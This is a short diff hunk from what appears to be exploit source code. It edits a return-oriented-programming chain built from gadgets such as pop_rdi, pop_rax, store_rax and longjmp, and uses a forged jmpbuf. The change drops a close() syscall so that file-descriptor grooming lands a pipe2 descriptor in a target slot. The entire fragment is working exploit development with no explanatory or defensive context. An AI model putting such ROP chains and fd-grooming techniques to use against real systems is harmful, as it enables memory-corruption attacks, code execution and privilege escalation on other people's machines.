@@ -3185,11 +3185,8 @@ return;
     p12fdPush(trampoline);
     p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + RESULT_OFF + 0x28);
     p12fdPush(targets.store_rax);
-    p12fdPush(targets.pop_rax); p12fdPush(6);
-    p12fdPush(targets.pop_rdi); p12fdPush(p12fdV2_fd);
-    p12fdPush(trampoline);
-    p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + RESULT_OFF + 0x38);
-    p12fdPush(targets.store_rax);
+    // Keep p12fdV2_fd open so only p12v_fd's low fd is free before pipe2;
+    // otherwise pipe2 takes both low fds and never lands in tgtFd.
     p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + JMPBUF_ORIG);
     p12fdPush(targets.ret); p12fdPush(targets.longjmp_fn);
     forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
